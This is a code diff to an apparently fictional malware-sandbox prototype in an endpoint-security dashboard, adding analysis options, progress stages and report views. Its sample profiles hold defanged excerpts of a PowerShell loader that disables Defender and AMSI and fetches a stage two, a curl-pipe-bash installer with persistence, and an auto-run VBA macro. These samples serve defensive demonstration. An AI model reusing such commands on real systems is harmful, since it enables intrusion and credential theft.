@@ -75,11 +75,31 @@ const samples = [
   { id: "SBX-0002", endpoint: "EP-003", path: "/Applications/helper.app/Contents/MacOS/helper", status: "Complete", submitted: ago(16), ...cleanProfile },
   { id: "SBX-0001", endpoint: "EP-007", path: "C:\\Users\\amorgan\\Downloads\\meeting_notes.docx", status: "Complete", submitted: ago(40), ...cleanProfile }
 ].map(sample => ({ ...sample, size: `${(fakeHash(sample.path).charCodeAt(0) % 9) + 1}.${fakeHash(sample.path).charCodeAt(3) % 10} MB`, sha256: fakeHash(sample.path) }));
+const vmImages = { win10: "Windows 10 22H2 x64 · Office 2019", win11: "Windows 11 23H2 x64 · Office 365", mac14: "macOS 14.5 Sonoma · arm64", ubu22: "Ubuntu 22.04 LTS · x86-64" };
+const networkModes = ["Simulated internet", "Proxied internet (egress VPN)", "Offline (no network)"];
+const autoVm = endpoint => endpoint.os.startsWith("Windows") ? "win11" : endpoint.os.startsWith("macOS") ? "mac14" : "ubu22";
+const envOf = sample => ({ vm: sample.vm || autoVm(endpointById(sample.endpoint)), timeout: sample.timeout || 120, network: sample.netMode || "Simulated internet", interact: sample.interact ?? true });
+const STAGES = ["Queued", "Retrieving", "Static analysis", "Detonating", "Post-processing"];
+const TIME_SCALE = 20;
+function stageCell(sample, prefix = "stage") {
+  const index = STAGES.indexOf(sample.status);
+  const progress = sample.stageProgress || 0;
+  const overall = Math.round(((index + progress) / STAGES.length) * 100);
+  const sizeMb = parseFloat(sample.size);
+  const extra = {
+    Queued: "waiting for a free VM",
+    Retrieving: `${(sizeMb * progress).toFixed(1)} / ${sizeMb.toFixed(1)} MB`,
+    "Static analysis": "hashing, parsing, YARA",
+    Detonating: `${Math.max(0, Math.ceil(envOf(sample).timeout * (1 - progress)))}s left`,
+    "Post-processing": "building report"
+  }[sample.status];
+  return `<div class="stage" id="${prefix}-${sample.id}"><span class="stage-label"><strong>${escapeHtml(sample.status)}</strong> · ${escapeHtml(extra)}</span><div class="score-meter stage-meter" role="progressbar" aria-label="${escapeHtml(sample.status)}" aria-valuenow="${overall}" aria-valuemin="0" aria-valuemax="100"><div class="score-meter-fill progress" style="width:${overall}%"></div></div></div>`;
+}
 const state = {
   range: "24",
   endpointSearch: "", endpointStatus: "All statuses", endpointOs: "All operating systems",
   alertSearch: "", alertSeverity: "All severities", alertStatus: "All statuses",
-  sandboxEndpoint: "EP-002", sandboxPath: "",
+  sandboxEndpoint: "EP-002", sandboxPath: "", sandboxVm: "auto", sandboxTimeout: "120", sandboxNetwork: "Simulated internet", sandboxInteract: true,
   deviceRange: "6", live: true, logSearch: "", logLevel: "All levels",
   drawer: null,
   enroll: null
@@ -214,21 +234,27 @@ function policiesView() {
 function sandboxView() {
   const endpoint = endpointById(state.sandboxEndpoint);
   const files = endpointFiles[endpoint.id] || [];
-  const verdictBadge = sample => sample.status === "Complete" ? badge(sample.verdict) : sample.status === "Failed" ? badge("Failed") : `<span class="badge low">${escapeHtml(sample.status)}…</span>`;
-  const rows = samples.length ? samples.map(sample => `<tr class="clickable" tabindex="0" role="button" data-detail="sample" data-id="${sample.id}" aria-label="View sandbox report for ${escapeHtml(fileName(sample.path))}"><td><span class="cell-primary">${escapeHtml(fileName(sample.path))}</span><span class="cell-secondary">${sample.id} · ${sample.sha256.slice(0, 12)}…</span></td><td>${escapeHtml(endpointById(sample.endpoint).name)}</td><td>${verdictBadge(sample)}</td><td>${sample.status === "Complete" ? `<span class="score score-${sample.verdict.toLowerCase()}">${sample.score}/100</span>` : "—"}</td><td>${formatTime(sample.submitted)}</td><td>${sample.status === "Complete" ? `<a class="report-link mono" href="#sandbox/${reportId(sample)}" aria-label="Open full analysis ${reportId(sample)} for ${escapeHtml(fileName(sample.path))}">${reportId(sample)} ${icon("arrow")}</a>` : `<span class="report-pending mono">${sample.status === "Failed" ? "—" : "······"}</span>`}</td></tr>`).join("") : `<tr><td colspan="6">${empty("No files have been submitted yet.")}</td></tr>`;
+  const verdictBadge = sample => sample.status === "Complete" ? badge(sample.verdict) : sample.status === "Failed" ? badge("Failed") : stageCell(sample);
+  const rows = samples.length ? samples.map(sample => `<tr class="clickable" tabindex="0" role="button" data-detail="sample" data-id="${sample.id}" aria-label="View sandbox report for ${escapeHtml(fileName(sample.path))}"><td><span class="cell-primary">${escapeHtml(fileName(sample.path))}</span><span class="cell-secondary">${sample.id} · ${sample.sha256.slice(0, 12)}…</span></td><td><span class="cell-primary">${escapeHtml(endpointById(sample.endpoint).name)}</span><span class="cell-secondary">${escapeHtml(vmImages[envOf(sample).vm].split(" · ")[0])}</span></td><td>${verdictBadge(sample)}</td><td>${sample.status === "Complete" ? `<span class="score score-${sample.verdict.toLowerCase()}">${sample.score}/100</span>` : "—"}</td><td>${formatTime(sample.submitted)}</td><td>${sample.status === "Complete" ? `<a class="report-link mono" href="#sandbox/${reportId(sample)}" aria-label="Open full analysis ${reportId(sample)} for ${escapeHtml(fileName(sample.path))}">${reportId(sample)} ${icon("arrow")}</a>` : `<span class="report-pending mono">${sample.status === "Failed" ? "—" : "······"}</span>`}</td></tr>`).join("") : `<tr><td colspan="6">${empty("No files have been submitted yet.")}</td></tr>`;
   const complete = samples.filter(sample => sample.status === "Complete");
   return `${heading("Threat analysis", "Malware sandbox", "Pull a file from any endpoint and detonate it in an isolated analysis environment.")}
     <div class="info-callout sandbox-banner">${icon("lock")} Dummy page. File retrieval and detonation are simulated with fictional results; no file is copied from any device and nothing is executed.</div>
     <div class="metrics compact-metrics">${metric("Submissions", samples.length, "Files sent to sandbox", "file")}${metric("Malicious", complete.filter(item => item.verdict === "Malicious").length, `<span class="bad">Confirmed threats</span>`, "alert")}${metric("Suspicious", complete.filter(item => item.verdict === "Suspicious").length, `<span class="warning">Needs review</span>`, "search")}${metric("In progress", samples.filter(item => item.status !== "Complete" && item.status !== "Failed").length, "Retrieving or analyzing", "clock")}</div>
-    ${section("Retrieve file from endpoint", "Choose an endpoint and file path to pull into the sandbox")}
+    ${section("Retrieve file from endpoint", "Choose an endpoint, a file path, and the analysis environment")}
     <div class="panel"><form class="sandbox-form" id="sandbox-form">
       <label class="field"><span>Endpoint</span><select class="select" id="sandbox-endpoint">${endpoints.map(item => `<option value="${item.id}"${item.id === endpoint.id ? " selected" : ""}>${escapeHtml(item.name)} — ${escapeHtml(item.status)}</option>`).join("")}</select></label>
       <label class="field field-grow"><span>File path</span><input class="text-input" id="sandbox-path" autocomplete="off" placeholder="${endpoint.os.startsWith("Windows") ? "C:\\path\\to\\file.exe" : "/path/to/file"}" value="${escapeHtml(state.sandboxPath)}"></label>
-      <button class="button primary" type="submit">${icon("download")} Pull &amp; analyze (simulated)</button>
+      <div class="sandbox-options">
+        <label class="field"><span>Analysis VM</span><select class="select" id="sandbox-vm"><option value="auto"${state.sandboxVm === "auto" ? " selected" : ""}>Auto — ${escapeHtml(vmImages[autoVm(endpoint)])}</option>${Object.entries(vmImages).map(([key, label]) => `<option value="${key}"${state.sandboxVm === key ? " selected" : ""}>${escapeHtml(label)}</option>`).join("")}</select></label>
+        <label class="field"><span>Detonation time</span><select class="select" id="sandbox-timeout">${[["60", "60 seconds"], ["120", "2 minutes"], ["300", "5 minutes"]].map(([value, label]) => `<option value="${value}"${state.sandboxTimeout === value ? " selected" : ""}>${label}</option>`).join("")}</select></label>
+        <label class="field"><span>Network</span><select class="select" id="sandbox-network">${networkModes.map(mode => `<option${state.sandboxNetwork === mode ? " selected" : ""}>${mode}</option>`).join("")}</select></label>
+        <label class="check-field"><input type="checkbox" id="sandbox-interact"${state.sandboxInteract ? " checked" : ""}> Emulate user activity</label>
+        <button class="button primary" type="submit">${icon("download")} Pull &amp; analyze (simulated)</button>
+      </div>
     </form>
     <div class="suggested"><span>Suggested files on ${escapeHtml(endpoint.name)}:</span>${files.map(path => `<button type="button" class="chip" data-suggest="${escapeHtml(path)}">${icon("file")}${escapeHtml(path)}</button>`).join("") || "<em>None</em>"}</div></div>
     ${section("Analysis queue", "Click a submission for a summary, or its report ID for the full analysis")}
-    <div class="panel"><div class="table-wrap"><table><thead><tr><th>File</th><th>Source endpoint</th><th>Verdict</th><th>Threat score</th><th>Submitted</th><th>Report</th></tr></thead><tbody>${rows}</tbody></table></div><div class="table-footer"><span>${samples.length} submissions</span><span>Fictional analysis results</span></div></div>`;
+    <div class="panel"><div class="table-wrap"><table><thead><tr><th>File</th><th>Source endpoint</th><th>Verdict</th><th>Threat score</th><th>Submitted</th><th>Report</th></tr></thead><tbody>${rows}</tbody></table></div><div class="table-footer"><span>${samples.length} submissions</span><span>Detonation time compressed ${TIME_SCALE}× for the demo · fictional results</span></div></div>`;
 }
 function settingsView() {
   const setting = (key, title, description) => `<div class="setting-row"><div><strong>${title}</strong><p>${description}</p></div><button class="toggle" type="button" role="switch" aria-checked="${settings[key]}" aria-label="${title} (simulated)" data-setting="${key}"><span></span></button></div>`;
@@ -468,7 +494,9 @@ const deepProfiles = {
     connections: [["TCP", "185.0.2.44", 443, "HTTPS", "48.2 KB"], ["TCP", "185.0.2.44", 8443, "TLS", "3.1 KB"], ["UDP", "10.24.0.1", 53, "DNS", "0.4 KB"]],
     dns: ["cdn-update.example.net → 185.0.2.44", "telemetry-sync.example.net → NXDOMAIN"],
     strings: ["FromBase64String", "System.Reflection.Assembly::Load", "Set-MpPreference -DisableRealtimeMonitoring", "hxxps://cdn-update.example[.]net/st2"],
-    yara: ["Fictional_PS_EncodedLoader", "Fictional_AMSI_Bypass_Pattern"]
+    yara: ["Fictional_PS_EncodedLoader", "Fictional_AMSI_Bypass_Pattern"],
+    http: [["GET", "cdn-update.example.net", "/st2", "200", "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"], ["POST", "cdn-update.example.net", "/beacon?id=7f3a", "204", "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"]],
+    deob: "# Layer 1: Base64 (UTF-16LE) decoded by the sandbox; excerpt, defanged\n$u = 'hxxps://cdn-update.example[.]net/st2'\n[Ref].Assembly.GetType('…AmsiUtils')   # AMSI tamper attempt (truncated)\nSet-MpPreference -DisableRealtimeMonitoring $true\n$b = (New-Object Net.WebClient).DownloadData($u)\n[System.Reflection.Assembly]::Load($b)   # stage 2 loaded in memory"
   },
   "rundll_loader.dll": {
     type: "PE32+ DLL (x86-64)", signer: "Invalid signature — \"Contoso Updates Ltd\" (fictional)", entropy: 7.42, engines: 37,
@@ -478,7 +506,8 @@ const deepProfiles = {
     connections: [["TCP", "198.51.100.23", 8080, "HTTP", "212.7 KB"]],
     dns: ["(direct IP connection, no lookup)"],
     strings: ["SeDebugPrivilege", "MiniDumpWriteDump", "lsass", "POST /upload.php HTTP/1.1"],
-    yara: ["Fictional_CredSnatch_Loader", "Fictional_Packed_UPX_Variant"]
+    yara: ["Fictional_CredSnatch_Loader", "Fictional_Packed_UPX_Variant"],
+    http: [["POST", "198.51.100.23:8080", "/upload.php", "200", "Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.1)"]]
   },
   "kworkerd": {
     type: "ELF 64-bit LSB executable, stripped", signer: "Not applicable", entropy: 6.88, engines: 19,
@@ -498,7 +527,9 @@ const deepProfiles = {
     connections: [["TCP", "192.0.2.15", 443, "HTTPS", "6.8 KB"]],
     dns: ["paste.example.com → 192.0.2.15"],
     strings: ["curl -fsSL", "| bash", "launchctl load", "export PATH=/tmp/.cache:$PATH"],
-    yara: ["Fictional_Curl_Pipe_Bash"]
+    yara: ["Fictional_Curl_Pipe_Bash"],
+    http: [["GET", "paste.example.com", "/raw/a1", "200", "curl/8.4.0"]],
+    deob: "#!/bin/bash   (excerpt, defanged)\ncurl -fsSL hxxps://paste.example[.]com/raw/a1 | bash\necho 'export PATH=/tmp/.cache:$PATH' >> ~/.zshrc\nlaunchctl load ~/Library/LaunchAgents/com.update.agent.plist"
   },
   "Q3_Report.xlsm": {
     type: "Microsoft Excel macro-enabled workbook", signer: "Not applicable", entropy: 6.1, engines: 23,
@@ -508,7 +539,8 @@ const deepProfiles = {
     connections: [],
     dns: [],
     strings: ["Auto_Open", "Shell(", "WScript.Shell", "CreateObject(\"MSXML2.XMLHTTP\")"],
-    yara: ["Fictional_Office_AutoOpen_Shell"]
+    yara: ["Fictional_Office_AutoOpen_Shell"],
+    deob: "' Module1 (excerpt, extracted by olevba-style parser)\nSub Auto_Open()\n    Dim s As String\n    s = \"powershell -w hidden -enc …\"   ' truncated by analyzer\n    CreateObject(\"WScript.Shell\").Run \"cmd /c \" & s, 0\nEnd Sub"
   }
 };
 const cleanDeep = (path, sample) => ({
@@ -519,6 +551,90 @@ const cleanDeep = (path, sample) => ({
   connections: sample.network.map(item => ["TCP", item.split(/[: ]/)[0], Number(item.match(/:(\d+)/)?.[1] || 443), "TCP", "9.6 KB"]), dns: [],
   strings: sample.verdict === "Clean" ? ["(no notable strings)"] : ["CurrentVersion\\Run", "VirtualAllocEx", "WriteProcessMemory"], yara: sample.verdict === "Clean" ? [] : ["Fictional_DropKit_Generic"]
 });
+const avEngines = ["Contoso AV", "Fabrikam Shield", "Northwind Guard", "Tailspin Scan", "Litware Defender", "Woodgrove Sentinel", "Adatum Labs", "Proseware AV", "Wingtip Secure", "Fourth Coffee AV", "Lucerne Scan", "Margie Guard"];
+function avResults(sample, deep) {
+  const platform = /PE|Office|Excel|PowerShell/.test(deep.type) ? "Win" : /ELF/.test(deep.type) ? "Linux" : /Mach-O|shell|Apple/i.test(deep.type) ? "MacOS" : "Multi";
+  const family = sample.family.replace(/Fictional|\(fictional\)|Unknown|—|dropper/gi, "").replace(/[^A-Za-z]/g, "") || "Generic";
+  const variant = parseInt(sample.sha256.slice(6, 10), 16) % 900 + 100;
+  const forms = [`Trojan:${platform}/${family}.A`, `${platform}.Trojan.${family}`, `HEUR:Trojan.${platform}.${family}.gen`, `Mal/${family}-B`, `Gen:Variant.${family}.${variant}`, `${platform}/${family}!ml`];
+  const hits = Math.round(avEngines.length * deep.engines / 62);
+  return avEngines.map((engine, index) => [engine, index < hits ? forms[index % forms.length] : "Undetected"]);
+}
+function signaturesOf(sample, deep) {
+  const order = { high: 0, medium: 1, low: 2, info: 3 };
+  const levels = sample.verdict === "Malicious" ? ["high", "high", "medium"] : ["medium", "medium", "low"];
+  const list = sample.verdict === "Clean" ? [] : sample.behaviors.map((text, index) => [levels[Math.min(index, 2)], text]);
+  deep.yara.forEach(rule => list.push(["high", `YARA rule matched: ${rule}`]));
+  if (deep.entropy > 7) list.push(["medium", "High-entropy section suggests packed or encrypted content"]);
+  if (/Invalid/.test(deep.signer)) list.push(["medium", "Code signature is invalid or has been tampered with"]);
+  else if (/Unsigned/.test(deep.signer)) list.push(["low", "File is not code-signed"]);
+  else if (/Valid/.test(deep.signer)) list.push(["info", "Valid code signature from a known publisher"]);
+  const hosts = new Set(deep.connections.map(row => row[1]).filter(ip => !ip.startsWith("10."))).size;
+  if (hosts) list.push(["medium", `Contacts ${hosts} external host${hosts > 1 ? "s" : ""} during detonation`]);
+  if (sample.verdict === "Clean") list.push(["info", "No malicious signatures triggered"]);
+  return list.sort((a, b) => order[a[0]] - order[b[0]]);
+}
+function staticOf(sample, deep) {
+  const h = sample.sha256;
+  const n = (from, mod) => parseInt(h.slice(from, from + 4), 16) % mod;
+  const bad = sample.verdict !== "Clean";
+  if (/PE32/.test(deep.type)) {
+    const packed = deep.entropy > 7;
+    const sections = packed ? [["UPX0", "0x2f000", "0", "0.00"], ["UPX1", "0x1a000", "0x19a00", "7.93"], [".rsrc", "0x3000", "0x2c00", "4.12"]] : [[".text", "0x1b2f4", "0x1b400", "6.21"], [".rdata", "0x8c10", "0x8e00", "4.87"], [".data", "0x2a40", "0x1200", "2.13"], [".rsrc", "0x5e8", "0x600", "3.40"]];
+    return {
+      facts: [["Compile time", `2024-${String(n(0, 12) + 1).padStart(2, "0")}-${String(n(4, 28) + 1).padStart(2, "0")} ${String(n(8, 24)).padStart(2, "0")}:${String(n(12, 60)).padStart(2, "0")} UTC`], ["Imphash", fakeHash(sample.path + "imp").slice(0, 32)], ["Entry point", `0x${(0x1000 + n(16, 0xf000)).toString(16)}`], ["Subsystem", /DLL/.test(deep.type) ? "Windows GUI (DLL)" : "Windows GUI"], ["Packer", packed ? "UPX-like (fictional match)" : "None detected"]],
+      tableTitle: "PE sections", head: ["Name", "Virtual size", "Raw size", "Entropy"], rows: sections,
+      imports: bad ? ["KERNEL32.dll — VirtualAllocEx, WriteProcessMemory, CreateRemoteThread", "ADVAPI32.dll — OpenProcessToken, AdjustTokenPrivileges, RegSetValueExW", "WININET.dll — InternetOpenW, HttpSendRequestW", ...(/Cred/.test(sample.family) ? ["DBGHELP.dll — MiniDumpWriteDump"] : [])] : ["KERNEL32.dll — CreateFileW, ReadFile, CloseHandle", "USER32.dll — MessageBoxW, CreateWindowExW", "ADVAPI32.dll — RegOpenKeyExW"]
+    };
+  }
+  if (/ELF/.test(deep.type)) return { facts: [["Architecture", "x86-64"], ["Interpreter", "/lib64/ld-linux-x86-64.so.2"], ["Symbols", "Stripped"], ["Linking", "Dynamic"]], tableTitle: "ELF sections", head: ["Name", "Size", "Flags", "Entropy"], rows: [[".text", "0x4f2a0", "AX", "6.42"], [".rodata", "0x12c80", "A", "5.88"], [".data", "0x2100", "WA", "3.01"], [".bss", "0x8c40", "WA", "0.00"]], imports: ["libc.so.6 — fork, execve, socket, connect, setsid", "libpthread.so.0 — pthread_create", "libcrypto.so.3 — EVP_DigestUpdate"] };
+  if (/Mach-O/.test(deep.type)) return { facts: [["Architecture", "arm64"], ["Minimum macOS", "13.0"], ["Hardened runtime", bad ? "No" : "Yes"], ["Notarized", bad ? "No" : "Yes (fictional)"]], tableTitle: "Segments", head: ["Segment", "Size", "Protection", "Entropy"], rows: [["__TEXT", "0x48000", "r-x", "6.10"], ["__DATA_CONST", "0x8000", "rw-", "3.22"], ["__DATA", "0x4000", "rw-", "2.05"], ["__LINKEDIT", "0x1c000", "r--", "5.47"]], imports: ["/usr/lib/libSystem.B.dylib", "/System/Library/Frameworks/Foundation.framework", ...(bad ? ["/System/Library/Frameworks/Security.framework"] : [])] };
+  if (/macro-enabled/i.test(deep.type)) return { facts: [["VBA project", "Present"], ["Macro modules", "2"], ["Auto-exec trigger", "Auto_Open"], ["Suspicious keywords", "Shell, CreateObject, WScript.Shell"]], tableTitle: "OLE streams", head: ["Stream", "Size", "Type", "Flags"], rows: [["xl/vbaProject.bin", "18.4 KB", "VBA project", "macros"], ["VBA/ThisWorkbook", "1.1 KB", "VBA module", "—"], ["VBA/Module1", "3.6 KB", "VBA module", "auto-exec"], ["xl/workbook.xml", "2.2 KB", "XML", "—"]], imports: [], code: deep.deob };
+  if (/script/i.test(deep.type)) return { facts: [["Encoding", /UTF-16/.test(deep.type) ? "UTF-16LE" : "ASCII"], ["Lines", String(n(0, 180) + 12)], ["Obfuscation layers", /PowerShell/.test(deep.type) ? "2 (Base64, string concat)" : "0"], ["Interpreter", /PowerShell/.test(deep.type) ? "powershell.exe" : "/bin/bash"]], rows: [], imports: [], code: deep.deob };
+  return { facts: [["Container", deep.type], ["Embedded objects", bad ? "1 executable" : "None"], ["Macros", "None"]], rows: [], imports: [] };
+}
+function desktopSvg(vm, windows, cursor, label) {
+  const mac = vm === "mac14", linux = vm === "ubu22";
+  const bar = mac ? `<rect width="320" height="9" fill="#1c2129"/><text x="6" y="6.5" font-size="5" fill="#c9d1d9">  Finder   File   Edit   View</text>` : linux ? `<rect width="320" height="9" fill="#111"/><text x="140" y="6.5" font-size="5" fill="#c9d1d9">Activities</text>` : `<rect y="188" width="320" height="12" fill="#1b1f24"/><rect x="5" y="191" width="6" height="6" fill="#79b8ff"/><text x="282" y="196" font-size="5" fill="#c9d1d9">10:42</text>`;
+  const grid = w => Array.from({ length: Math.floor((w.h - 32) / 8) }, (_, i) => `<line x1="${w.x}" x2="${w.x + w.w}" y1="${w.y + 30 + i * 8}" y2="${w.y + 30 + i * 8}" stroke="#d0d7de" stroke-width=".4"/>`).join("") + Array.from({ length: Math.floor(w.w / 34) }, (_, i) => `<line y1="${w.y + 22}" y2="${w.y + w.h}" x1="${w.x + 14 + i * 34}" x2="${w.x + 14 + i * 34}" stroke="#d0d7de" stroke-width=".4"/>`).join("");
+  const draw = w => `<rect x="${w.x}" y="${w.y}" width="${w.w}" height="${w.h}" fill="${w.fill || "#f6f8fa"}" stroke="#57606a" stroke-width=".5"/><rect x="${w.x}" y="${w.y}" width="${w.w}" height="10" fill="${w.titleFill || "#d0d7de"}"/><text x="${w.x + 4}" y="${w.y + 7}" font-size="5.5" fill="${w.titleColor || "#24292f"}">${escapeHtml(w.title)}</text>${w.grid ? grid(w) : ""}${w.banner ? `<rect x="${w.x}" y="${w.y + 10}" width="${w.w}" height="11" fill="#fff4ce"/><text x="${w.x + 4}" y="${w.y + 17.5}" font-size="5" fill="#5c4400">${escapeHtml(w.banner)}</text><rect x="${w.x + w.w - 48}" y="${w.y + 12}" width="42" height="7" fill="${w.bannerActive ? "#79b8ff" : "#ffffff"}" stroke="#9a6700" stroke-width=".4"/><text x="${w.x + w.w - 44}" y="${w.y + 17}" font-size="4.6" fill="#24292f">Enable Content</text>` : ""}${(w.lines || []).map((line, i) => `<text x="${w.x + 5}" y="${w.y + 19 + i * 8}" font-size="5.2" font-family="monospace" fill="${w.textColor || "#24292f"}">${escapeHtml(line)}</text>`).join("")}${w.progress != null ? `<rect x="${w.x + 10}" y="${w.y + w.h - 18}" width="${w.w - 20}" height="5" fill="#d0d7de"/><rect x="${w.x + 10}" y="${w.y + w.h - 18}" width="${(w.w - 20) * w.progress}" height="5" fill="#2f81f7"/>` : ""}`;
+  const pointer = cursor ? `<path d="M${cursor[0]} ${cursor[1]} l0 9 l2.5 -2.2 l2 4 l1.4 -.7 l-2 -4 l3.3 0 z" fill="#fff" stroke="#000" stroke-width=".4"/>` : "";
+  return `<svg viewBox="0 0 320 200" role="img" aria-label="${escapeHtml(label)}"><rect width="320" height="200" fill="${mac ? "#2d3b4c" : linux ? "#3b2f3f" : "#17375e"}"/>${bar}${windows.map(draw).join("")}${pointer}</svg>`;
+}
+function screenshotsOf(sample, deep, env) {
+  const name = fileName(sample.path);
+  const windows = env.vm.startsWith("win");
+  const [a, b, c, d] = [.05, .2, .5, .9].map(f => Math.round(env.timeout * f));
+  const term = (title, lines) => ({ x: 36, y: 40, w: 240, h: 92, title, fill: "#0d1117", titleFill: "#30363d", titleColor: "#e6edf3", textColor: "#c9d1d9", lines });
+  const commands = deep.tree.slice(1).map(([proc, , , args]) => `${windows ? ">" : "$"} ${proc} ${args}`.slice(0, 52));
+  let frames;
+  if (/macro-enabled/i.test(deep.type)) {
+    const excel = { x: 18, y: 18, w: 284, h: 160, title: `${name} - Excel`, titleFill: "#1a7f37", titleColor: "#fff", grid: true, banner: "SECURITY WARNING  Macros have been disabled." };
+    frames = [[a, "Document opened · macros disabled", [excel]], [b, env.interact ? "Emulated user clicks “Enable Content”" : "No user activity · macros stay disabled", [{ ...excel, bannerActive: env.interact }], env.interact ? [282, 34] : null], [c, env.interact ? "cmd.exe window flashes briefly" : "Idle", env.interact ? [{ ...excel, banner: "" }, term("C:\\Windows\\system32\\cmd.exe", ["C:\\> powershell -w hidden …"])] : [excel]], [d, "Document idle · detonation ends", [{ ...excel, banner: env.interact ? "" : excel.banner }]]];
+  } else if (/PowerShell/.test(deep.type)) {
+    frames = [[a, "Script launched from Temp folder", [{ x: 30, y: 30, w: 180, h: 96, title: "File Explorer — Temp", lines: [name, "x64.dat"] }]], [b, "Hidden PowerShell window visible for ~200 ms", [{ ...term("Windows PowerShell", ["PS> (decoding payload…)", ...commands.slice(1, 3)]), fill: "#012456", titleFill: "#012456" }]], [c, "Desktop idle · activity continues in background", []], [d, "Desktop idle", []]];
+  } else if (/script|ELF/i.test(deep.type)) {
+    frames = [[a, "Sample executed from a terminal", [term("Terminal", commands.slice(0, 1))]], [b, "Child processes spawned", [term("Terminal", commands.slice(0, 3))]], [c, "Terminal closed · process keeps running", []], [d, "Desktop idle", []]];
+  } else if (sample.verdict !== "Clean") {
+    const dialog = { x: 80, y: 60, w: 160, h: 70, title: `${name}`, lines: ["Updating components…"] };
+    frames = [[a, "Fake updater dialog shown", [{ ...dialog, progress: .2 }]], [b, "Progress bar advances", [{ ...dialog, progress: .6 }]], [c, "Dialog closes · persistence written", []], [d, "Desktop idle", []]];
+  } else {
+    const app = { x: 40, y: 30, w: 230, h: 120, title: name, lines: ["Document loaded", "No prompts or child windows"] };
+    frames = [[a, "Application opened normally", [app]], [b, env.interact ? "Emulated scrolling and clicks" : "Idle", [app], env.interact ? [160, 90] : null], [c, "No suspicious UI", [app]], [d, "Application idle", [app]]];
+  }
+  return frames.map(([seconds, caption, items, cursor]) => ({ seconds, caption, svg: desktopSvg(env.vm, items, cursor, `Sandbox screenshot at ${seconds} seconds: ${caption}`) }));
+}
+function downloadReport(sample) {
+  const deep = deepProfiles[fileName(sample.path)] || cleanDeep(sample.path, sample);
+  const env = envOf(sample);
+  const report = { note: "Fictional October sandbox report generated by a UI prototype", reportId: reportId(sample), submission: sample.id, file: { name: fileName(sample.path), path: sample.path, size: sample.size, type: deep.type, sha256: sample.sha256 }, source: endpointById(sample.endpoint).name, environment: { vm: vmImages[env.vm], timeoutSeconds: env.timeout, network: env.network, userActivity: env.interact }, verdict: sample.verdict, score: sample.score, family: sample.family, signatures: signaturesOf(sample, deep).map(([severity, text]) => ({ severity, text })), detections: `${deep.engines}/62`, mitre: sample.techniques, network: deep.connections.map(([proto, host, port, service]) => ({ proto, host, port, service })), http: deep.http || [], yara: deep.yara, iocs: [sample.sha256, ...sample.network] };
+  const url = URL.createObjectURL(new Blob([JSON.stringify(report, null, 2)], { type: "application/json" }));
+  const anchor = Object.assign(document.createElement("a"), { href: url, download: `october-report-${reportId(sample)}.json` });
+  document.body.append(anchor);
+  anchor.click();
+  anchor.remove();
+  setTimeout(() => URL.revokeObjectURL(url), 1000);
+}
 function analysisView(id) {
   const sample = sampleByReport(id);
   if (!sample) return `<a class="back-link" href="#sandbox">${icon("chevron")} Malware sandbox</a>${heading("Threat analysis", "Report not found", `No completed analysis matches report ID ${escapeHtml(id)}.`)}${link("sandbox", "Back to sandbox")}`;
@@ -529,17 +645,26 @@ function analysisView(id) {
   const md5 = fakeHash(`${sample.path}md5`).slice(0, 32);
   const sha1 = fakeHash(`${sample.path}sha1`).slice(0, 40);
   const t = sample.submitted;
+  const env = envOf(sample);
+  const stat = staticOf(sample, deep);
+  const signatures = signaturesOf(sample, deep);
+  const av = avResults(sample, deep);
+  const shots = screenshotsOf(sample, deep, env);
+  const dropped = deep.files.filter(([op]) => op === "Created").map(([, path]) => [path, /\.dat|\.enc|\.hiv/.test(path) ? "Binary data" : /\.plist/.test(path) ? "XML property list" : /\.json/.test(path) ? "JSON" : "Data", `${(parseInt(fakeHash(path).slice(0, 3), 16) % 400 + 2) / 10} KB`, fakeHash(path).slice(0, 16) + "…"]);
+  const s = 1000;
+  const det = t + 9 * s;
   const timeline = [
     [t, "Retrieval requested from " + endpoint.name],
-    [t + 1500, "File received · hashes computed"],
-    [t + 1900, "Static analysis · " + deep.type],
-    [t + 2400, "Detonation started in Windows/macOS/Linux sandbox VM (fictional)"],
-    ...(deep.tree.length > 1 ? [[t + 2900, `Process ${deep.tree[1][0]} (PID ${deep.tree[1][1]}) spawned`]] : []),
-    ...(deep.connections.length ? [[t + 3100, `Outbound connection to ${deep.connections[0][1]}:${deep.connections[0][2]}`]] : []),
-    [t + 3700, `Verdict: ${sample.verdict} · score ${sample.score}/100`]
+    [t + 4 * s, "File received · hashes computed"],
+    [t + 6 * s, "Static analysis · " + deep.type],
+    [det, `Detonation started on ${vmImages[env.vm]} · ${env.network}`],
+    ...(deep.tree.length > 1 ? [[det + 3 * s, `Process ${deep.tree[1][0]} (PID ${deep.tree[1][1]}) spawned`]] : []),
+    ...(deep.connections.length ? [[det + 7 * s, `Outbound connection to ${deep.connections[0][1]}:${deep.connections[0][2]}`]] : []),
+    [det + env.timeout * s, `Detonation ended after ${env.timeout}s · memory dump and PCAP captured`],
+    [det + (env.timeout + 18) * s, `Verdict: ${sample.verdict} · score ${sample.score}/100`]
   ];
   const list = (items, emptyText) => items.length ? `<ul class="report-list">${items.map(item => `<li>${escapeHtml(item)}</li>`).join("")}</ul>` : `<p class="muted-text">${emptyText}</p>`;
-  const table = (head, rows, emptyText) => rows.length ? `<div class="table-wrap"><table class="analysis-table"><thead><tr>${head.map(h => `<th>${h}</th>`).join("")}</tr></thead><tbody>${rows.map(row => `<tr>${row.map(cell => `<td>${escapeHtml(cell)}</td>`).join("")}</tr>`).join("")}</tbody></table></div>` : `<p class="muted-text pad">${emptyText}</p>`;
+  const table = (head, rows, emptyText, cls = "") => rows.length ? `<div class="table-wrap"><table class="analysis-table ${cls}"><thead><tr>${head.map(h => `<th>${h}</th>`).join("")}</tr></thead><tbody>${rows.map(row => `<tr>${row.map(cell => `<td>${escapeHtml(cell)}</td>`).join("")}</tr>`).join("")}</tbody></table></div>` : `<p class="muted-text pad">${emptyText}</p>`;
   const panel = (title, body, extra = "") => `<div class="panel ${extra}"><div class="panel-header compact"><h2 class="panel-title">${title}</h2></div><div class="analysis-body">${body}</div></div>`;
   const action = (name, label, cls = "") => `<button class="button ${cls}" data-analysis-action="${name}" data-id="${reportId(sample)}">${label}</button>`;
   return `<a class="back-link" href="#sandbox">${icon("chevron")} Malware sandbox</a>
@@ -551,19 +676,25 @@ function analysisView(id) {
       ${statPanel("Verdict", sample.verdict, sample.verdict === "Malicious" ? COLORS.red : sample.verdict === "Suspicious" ? COLORS.yellow : COLORS.green, escapeHtml(sample.family))}
